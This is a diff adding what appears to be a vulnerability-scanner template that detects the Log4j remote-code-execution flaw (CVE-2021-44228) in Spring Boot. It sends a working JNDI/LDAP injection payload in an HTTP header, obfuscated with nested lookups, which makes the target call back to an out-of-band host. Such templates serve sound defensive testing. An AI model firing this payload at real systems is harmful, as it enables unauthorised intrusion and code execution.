@@ -1,0 +1,35 @@
+id: springboot-log4j-rce
+info:
+  name: Spring Boot - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - springboot
+  - rce
+  - oast
+  - log4j
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    X-Api-Version: ${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.xapiversion.{{interactsh-url}}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
